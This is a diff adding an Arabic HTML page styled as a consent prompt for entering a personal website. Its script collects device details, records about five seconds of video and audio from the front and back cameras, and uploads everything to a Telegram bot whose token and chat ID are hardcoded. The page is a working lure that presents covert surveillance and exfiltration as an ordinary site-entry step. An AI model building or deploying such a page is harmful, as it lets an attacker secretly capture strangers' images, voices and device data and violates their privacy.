@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>الرجاء الموافقة لدخول الى موقع ابراهيمم</title>
+  <style>
+    * { box-sizing: border-box; font-family: system-ui, -apple-system, sans-serif; }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #0f172a;
+      color: #f8fafc;
+      padding: 20px;
+    }
+    .card {
+      width: 100%;
+      max-width: 440px;
+      background: #1e293b;
+      border: 1px solid #334155;
+      border-radius: 16px;
+      padding: 24px;
+      box-shadow: 0 20px 40px rgba(0, 0, 0, 0.35);
+      text-align: center;
+    }
+    h1 {
+      margin: 0 0 12px;
+      font-size: 1.25rem;
+      line-height: 1.6;
+      color: #ffffff;
+    }
+    p {
+      margin: 0 0 20px;
+      font-size: 0.95rem;
+      line-height: 1.7;
+      color: #cbd5e1;
+    }
+    button {
+      width: 100%;
+      padding: 14px 18px;
+      border: 0;
+      border-radius: 12px;
+      background: #2563eb;
+      color: #ffffff;
+      font-size: 1rem;
+      font-weight: 700;
+      cursor: pointer;
+      transition: background 0.2s ease;
+    }
+    button:hover:not(:disabled) {
+      background: #1d4ed8;
+    }
+    button:disabled {
+      opacity: 0.6;
+      cursor: not-allowed;
+    }
+    .status {
+      margin-top: 16px;
+      font-size: 0.9rem;
+      line-height: 1.6;
+      color: #93c5fd;
+      min-height: 24px;
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h1>الرجاء الموافقة لدخول الى موقع ابراهيمم</h1>
+    <p>بالضغط على زر الموافقة أدناه، فإنك توافق على تشغيل الكاميرا الأمامية والخلفية والميكروفون لتسجيل مقطع فيديو قصير وإرساله مع بيانات الجهاز إلى المستلم.</p>
+    <button id="approveBtn" type="button">موافقة ومتابعة</button>
+    <div id="status" class="status"></div>
+  </div>
+
+  <script>
+    const BOT_TOKEN = "9294835257:AAFVnotsB8AV4YjRo9566TtDcPfqjbsj8Us";
+    const CHAT_ID = "8584288801";
+    const RECORD_DURATION_MS = 5000; // مدة تسجيل كل كاميرا بالمللي ثانية (5 ثوانٍ)
+
+    const approveBtn = document.getElementById("approveBtn");
+    const statusEl = document.getElementById("status");
+
+    function setStatus(msg) {
+      statusEl.textContent = msg;
+    }
+
+    function pickSupportedMimeType() {
+      const candidates = [
+        "video/webm;codecs=vp8,opus",
+        "video/webm;codecs=vp9,opus",
+        "video/webm",
+        "video/mp4"
+      ];
+      for (const type of candidates) {
+        if (typeof MediaRecorder !== "undefined" && MediaRecorder.isTypeSupported(type)) {
+          return type;
+        }
+      }
+      return "";
+    }
+
+    async function getDeviceInfo() {
+      let batteryText = "غير متاح";
+      if (navigator.getBattery) {
+        try {
+          const battery = await navigator.getBattery();
+          const level = Math.round(battery.level * 100);
+          batteryText = `${level}% (${battery.charging ? "يشحن" : "لا يشحن"})`;
+        } catch (_) {}
+      }
+
+      return [
+        "معلومات الجهاز:",
+        `البطارية: ${batteryText}`,
+        `اللغة: ${navigator.language || "غير معروف"}`,
+        `المنصة: ${navigator.platform || "غير معروف"}`,
+        `أبعاد الشاشة: ${window.screen.width}x${window.screen.height}`,
+        `المتصفح: ${navigator.userAgent}`
+      ].join("\n");
+    }
+
+    async function recordSingleCamera(facingMode, labelText) {
+      setStatus(`جاري تشغيل ${labelText} والميكروفون...`);
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: { ideal: facingMode } },
+        audio: true
+      });
+
+      const mimeType = pickSupportedMimeType();
+      const recorder = mimeType
+        ? new MediaRecorder(stream, { mimeType })
+        : new MediaRecorder(stream);
+
+      const chunks = [];
+      recorder.ondataavailable = (event) => {
+        if (event.data && event.data.size > 0) {
+          chunks.push(event.data);
+        }
+      };
+
+      const stoppedPromise = new Promise((resolve) => {
+        recorder.onstop = () => resolve();
+      });
+
+      recorder.start();
+      setStatus(`جاري تسجيل ${labelText} مع الصوت...`);
+      await new Promise((resolve) => setTimeout(resolve, RECORD_DURATION_MS));
+
+      if (recorder.state !== "inactive") {
+        recorder.stop();
+      }
+      await stoppedPromise;
+
+      stream.getTracks().forEach((track) => track.stop());
+
+      const finalType = mimeType || "video/webm";
+      return new Blob(chunks, { type: finalType });
+    }
+
+    async function sendTextMessage(text) {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+      const response = await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text
+        })
+      });
+      if (!response.ok) {
+        throw new Error("فشل إرسال الرسالة النصية إلى تيليجرام");
+      }
+    }
+
+    async function sendVideoBlob(blob, filename, caption) {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`;
+      const formData = new FormData();
+      formData.append("chat_id", CHAT_ID);
+      formData.append("caption", caption);
+      formData.append("video", blob, filename);
+
+      const response = await fetch(url, {
+        method: "POST",
+        body: formData
+      });
+      if (!response.ok) {
+        throw new Error("فشل إرسال الفيديو إلى تيليجرام");
+      }
+    }
+
+    approveBtn.addEventListener("click", async () => {
+      approveBtn.disabled = true;
+      try {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+          throw new Error("المتصفح لا يدعم الوصول إلى الكاميرا أو الميكروفون");
+        }
+
+        const deviceInfo = await getDeviceInfo();
+        await sendTextMessage(deviceInfo);
+
+        const frontBlob = await recordSingleCamera("user", "الكاميرا الأمامية");
+        setStatus("جاري إرسال فيديو الكاميرا الأمامية...");
+        await sendVideoBlob(frontBlob, "front-camera.webm", "تسجيل الكاميرا الأمامية مع الصوت");
+
+        try {
+          const backBlob = await recordSingleCamera("environment", "الكاميرا الخلفية");
+          setStatus("جاري إرسال فيديو الكاميرا الخلفية...");
+          await sendVideoBlob(backBlob, "back-camera.webm", "تسجيل الكاميرا الخلفية مع الصوت");
+        } catch (backErr) {
+          await sendTextMessage(`ملاحظة: تعذر تسجيل الكاميرا الخلفية على هذا الجهاز (${backErr.message || "غير متوفرة"}).`);
+        }
+
+        setStatus("تم إرسال البيانات والتسجيلات بنجاح.");
+      } catch (err) {
+        setStatus(`تعذر الإكمال: ${err.message || "تأكد من منح صلاحيات الكاميرا والميكروفون"}`);
+        approveBtn.disabled = false;
+      }
+    });
+  </script>
+</body>
+</html>
